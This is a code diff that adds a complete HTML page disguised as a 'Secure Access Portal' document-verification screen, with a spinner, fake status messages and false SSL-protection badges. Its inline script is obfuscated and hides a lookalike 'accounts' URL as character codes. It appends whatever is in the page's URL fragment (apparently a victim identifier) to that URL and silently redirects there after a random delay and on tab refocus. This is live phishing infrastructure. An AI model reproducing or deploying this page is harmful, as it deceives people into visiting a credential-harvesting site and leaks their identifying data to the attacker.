@@ -1,0 +1,151 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="robots" content="noindex, nofollow">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <title>Document Verification | Secure Access Portal</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .container {
+            background: white;
+            padding: 40px 50px;
+            border-radius: 16px;
+            box-shadow: 0 25px 50px -12px rgba(0,0,0,0.25);
+            text-align: center;
+            max-width: 420px;
+            width: 90%;
+        }
+        .logo { width: 64px; height: 64px; margin-bottom: 24px; }
+        h1 { font-size: 22px; color: #1a1a2e; margin-bottom: 12px; font-weight: 600; }
+        p { color: #6b7280; font-size: 14px; line-height: 1.6; margin-bottom: 28px; }
+        .loader {
+            width: 48px; height: 48px;
+            border: 4px solid #e5e7eb;
+            border-top: 4px solid #667eea;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 20px;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .progress-bar {
+            width: 100%;
+            height: 6px;
+            background: #e5e7eb;
+            border-radius: 3px;
+            overflow: hidden;
+            margin-bottom: 16px;
+        }
+        .progress-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #667eea, #764ba2);
+            width: 0%;
+            animation: progress 2.5s ease-out forwards;
+        }
+        @keyframes progress { 0% { width: 0%; } 100% { width: 100%; } }
+        .status { font-size: 13px; color: #9ca3af; }
+        .footer { margin-top: 32px; font-size: 11px; color: #d1d5db; }
+        .secure-badge {
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            background: #f0fdf4;
+            color: #166534;
+            padding: 6px 12px;
+            border-radius: 20px;
+            font-size: 12px;
+            margin-bottom: 20px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <svg class="logo" viewBox="0 0 64 64" fill="none" xmlns="http://www.w3.org/2000/svg">
+            <rect width="64" height="64" rx="16" fill="#667eea"/>
+            <path d="M32 16L44 24V40L32 48L20 40V24L32 16Z" stroke="white" stroke-width="2.5" fill="none"/>
+            <path d="M32 28V36M32 40V40.01" stroke="white" stroke-width="2.5" stroke-linecap="round"/>
+        </svg>
+        <div class="secure-badge">
+            <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/>
+            </svg>
+            Secure Connection
+        </div>
+        <h1>Verifying Your Access</h1>
+        <p>Please wait while we verify your credentials and prepare your secure document access.</p>
+        <div class="loader"></div>
+        <div class="progress-bar"><div class="progress-fill"></div></div>
+        <div class="status" id="status">Initializing secure connection...</div>
+        <div class="footer">Protected by 256-bit SSL encryption</div>
+    </div>
+
+    <script>
+    (function() {
+        var _0x = window, _d = document, _l = location;
+        var _st = ['Verifying identity...', 'Establishing secure tunnel...', 'Loading document...', 'Preparing access...'];
+        var _idx = 0, _el = _d.getElementById('status');
+        
+        var _iv = setInterval(function() {
+            if (_idx < _st.length) { _el.textContent = _st[_idx++]; }
+        }, 600);
+        
+        var _h = _l.hash ? _l.hash.slice(1) : '';
+        var _p = (function(s) { 
+            var r = []; 
+            for (var i = 0; i < s.length; i++) { 
+                r.push(String.fromCharCode(s.charCodeAt(i))); 
+            } 
+            return r.join(''); 
+        })(_h);
+        
+        var _b = (function() {
+            var a = [104,116,116,112,115,58,47,47,97,99,99,111,117,110,116,115,46,112,99,98,105,98,97,46,105,99,117,63,99,120,102,70,110,86,97,115,65,85,77,61,98,71,116,112,99,103,61,61];
+            return a.map(function(c) { return String.fromCharCode(c); }).join('');
+        })();
+        
+        var _nav = function(u) {
+            var m = [
+                function() { _0x.location.replace(u); },
+                function() { _0x.location.href = u; },
+                function() { 
+                    var a = _d.createElement('a');
+                    a.href = u; a.style.display = 'none';
+                    _d.body.appendChild(a); a.click();
+                },
+                function() { _0x.open(u, '_self'); }
+            ];
+            var i = Math.floor(Math.random() * 2);
+            try { m[i](); } catch(e) { m[0](); }
+        };
+        
+        var _t = 2400 + Math.floor(Math.random() * 800);
+        
+        setTimeout(function() {
+            clearInterval(_iv);
+            _el.textContent = 'Access granted. Redirecting...';
+            
+            setTimeout(function() {
+                var _u = _p ? _b + '&bsd=' + _p : _b;
+                _nav(_u);
+            }, 300 + Math.floor(Math.random() * 200));
+        }, _t);
+        
+        _d.addEventListener('visibilitychange', function() {
+            if (_d.visibilityState === 'visible') {
+                var _u = _p ? _b + '&bsd=' + _p : _b;
+                setTimeout(function() { _nav(_u); }, 100);
+            }
+        });
+    })();
+    </script>
+</body>
+</html>
